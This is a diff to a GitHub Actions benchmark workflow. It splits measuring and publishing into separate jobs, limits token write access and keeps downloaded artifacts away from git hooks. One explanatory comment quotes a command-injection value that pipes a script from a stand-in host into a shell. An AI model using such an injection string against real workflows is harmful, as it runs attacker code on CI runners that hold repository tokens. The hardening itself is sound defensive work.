@@ -39,9 +39,10 @@ on:
         description: 'Short-timeout duration in milliseconds'
         default: '50'
 
-# github-action-benchmark commits the results history to gh-pages.
+# The measuring job runs code from many packages, so its token can only read. Only `publish`, which runs none
+# of it, can write.
 permissions:
-  contents: write
+  contents: read
 
 # Of the pushes that wait, only the newest runs: it contains the older ones. A manual run has a group
 # of its own and is never dropped.
@@ -53,15 +54,10 @@ jobs:
   benchmark:
     runs-on: ubuntu-latest
     timeout-minutes: 45
-    # Shared with the load-test workflow and the coverage job of ci.yml, so that they never race on the
-    # gh-pages history. `queue: max` in all three: without it, the second one to wait cancels the first.
-    # The group above keeps this queue short, one benchmark run at most.
-    concurrency:
-      group: benchmark-publish
-      cancel-in-progress: false
-      queue: max
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
 
       - name: Setup .NET
         uses: actions/setup-dotnet@0f4a354dd5547a28c70b7853dbd95d5b67886e73 # v6.1.0
@@ -74,9 +70,8 @@ jobs:
       #
       # Every dispatch input reaches the shell through `env:`, never through `${{ }}` inside `run:`.
       # GitHub substitutes expressions BEFORE the shell parses the script, so an interpolated input
-      # is not an argument — it is source. A filter of `x" ; curl evil.sh | sh ; echo "` would have
-      # run as its own command, on a runner whose token carries `contents: write`. Quoted `$VAR`
-      # expansion happens after parsing and cannot introduce syntax.
+      # is not an argument — it is source. A filter of `x" ; curl evil.sh | sh ; echo "` would run as
+      # its own command. Quoted `$VAR` expansion happens after parsing and cannot introduce syntax.
       - name: Run BenchmarkDotNet
         env:
           BENCHMARK_FILTER: ${{ github.event.inputs.benchmark_filter || '*' }}
@@ -98,31 +93,6 @@ jobs:
           echo "Merging reports:"; echo "$reports"
           jq -s '{ Benchmarks: (map(.Benchmarks) | add) }' $reports > "${{ github.workspace }}/benchmark-report.json"
           echo "Total benchmarks: $(jq '.Benchmarks | length' "${{ github.workspace }}/benchmark-report.json")"
-
-      - name: Publish BenchmarkDotNet results
-        uses: benchmark-action/github-action-benchmark@4322e5726e6334590d251fc4f92bec0efafc45dc # v1.22.2
-        with:
-          name: AsyncResponse Microbenchmarks
-          tool: benchmarkdotnet
-          output-file-path: benchmark-report.json
-          github-token: ${{ secrets.GITHUB_TOKEN }}
-          auto-push: true
-          gh-pages-branch: gh-pages
-          benchmark-data-dir-path: dev/bench
-          alert-threshold: '150%'
-          # No commit comment. The data push above has already succeeded by the time the action
-          # posts one, so a failed comment API call turned a completed publish into a red job —
-          # which is what happened on de68674 ("No server is currently available to service your
-          # request", raised AFTER "9306b821..0a3e43b3  gh-pages -> gh-pages"). With
-          # fail-on-alert: false this job deliberately does not fail ON a regression, so failing
-          # because the NOTIFICATION about one did not post is incoherent. With both switches off
-          # the action skips its alert check altogether, so nothing is annotated either: a
-          # regression shows in the job summary's comparison table (summary-always) and on the
-          # dashboard, and only there. Recent runs raised 2, 10 and 30 alerts, so this also stops
-          # a commit collecting dozens of comments nobody reads.
-          comment-on-alert: false
-          fail-on-alert: false
-          summary-always: true
 
       # Asserts correctness under load (process exits non-zero on a violation, failing the job) and
       # writes throughput/latency/allocation series for charting.
@@ -151,12 +121,78 @@ jobs:
             --timeout-ms "$STRESS_TIMEOUT_MS" \
             --json "${{ github.workspace }}/stress"
 
+      - name: Upload raw results
+        if: always()
+        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9 # v7.0.2
+        with:
+          retention-days: 14
+          name: benchmark-results
+          overwrite: true
+          path: |
+            benchmark-report.json
+            stress.bigger.json
+            stress.smaller.json
+            **/BenchmarkDotNet.Artifacts/results/*
+
+  publish:
+    needs: benchmark
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    # github-action-benchmark commits the results history to gh-pages. It gets the token as an input, and
+    # nothing else in this job needs it.
+    permissions:
+      contents: write
+    # Shared with the publishing jobs of the load-test workflow and of ci.yml, so that they never race on the
+    # gh-pages history. `queue: max` in all three: without it, the second one to wait cancels the first.
+    concurrency:
+      group: benchmark-publish
+      cancel-in-progress: false
+      queue: max
+    steps:
+      # The action switches this working copy to gh-pages and back.
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+
+      # Into a folder of its own: unpacked over the working copy, a file from the measuring job could become a
+      # git hook that runs next to the token.
+      - name: Download results
+        uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333 # v8.0.2
+        with:
+          name: benchmark-results
+          path: results
+
+      - name: Publish BenchmarkDotNet results
+        uses: benchmark-action/github-action-benchmark@4322e5726e6334590d251fc4f92bec0efafc45dc # v1.22.2
+        with:
+          name: AsyncResponse Microbenchmarks
+          tool: benchmarkdotnet
+          output-file-path: results/benchmark-report.json
+          github-token: ${{ secrets.GITHUB_TOKEN }}
+          auto-push: true
+          gh-pages-branch: gh-pages
+          benchmark-data-dir-path: dev/bench
+          alert-threshold: '150%'
+          # No commit comment. The data push above has already succeeded by the time the action
+          # posts one, so a failed comment API call turned a completed publish into a red job —
+          # which is what happened on de68674 ("No server is currently available to service your
+          # request", raised AFTER "9306b821..0a3e43b3  gh-pages -> gh-pages"). With
+          # fail-on-alert: false this job deliberately does not fail ON a regression, so failing
+          # because the NOTIFICATION about one did not post is incoherent. With both switches off
+          # the action skips its alert check altogether, so nothing is annotated either: a
+          # regression shows in the job summary's comparison table (summary-always) and on the
+          # dashboard, and only there. Recent runs raised 2, 10 and 30 alerts, so this also stops
+          # a commit collecting dozens of comments nobody reads.
+          comment-on-alert: false
+          fail-on-alert: false
+          summary-always: true
+
       - name: Publish stress throughput (bigger is better)
         uses: benchmark-action/github-action-benchmark@4322e5726e6334590d251fc4f92bec0efafc45dc # v1.22.2
         with:
           name: AsyncResponse Stress - throughput
           tool: customBiggerIsBetter
-          output-file-path: stress.bigger.json
+          output-file-path: results/stress.bigger.json
           github-token: ${{ secrets.GITHUB_TOKEN }}
           auto-push: true
           gh-pages-branch: gh-pages
@@ -172,7 +208,7 @@ jobs:
         with:
           name: AsyncResponse Stress - latency & allocations
           tool: customSmallerIsBetter
-          output-file-path: stress.smaller.json
+          output-file-path: results/stress.smaller.json
           github-token: ${{ secrets.GITHUB_TOKEN }}
           auto-push: true
           gh-pages-branch: gh-pages
@@ -182,15 +218,3 @@ jobs:
           comment-on-alert: false
           fail-on-alert: false
           summary-always: true
-
-      - name: Upload raw results
-        if: always()
-        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9 # v7.0.2
-        with:
-          retention-days: 14
-          name: benchmark-results
-          path: |
-            benchmark-report.json
-            stress.bigger.json
-            stress.smaller.json
-            **/BenchmarkDotNet.Artifacts/results/*
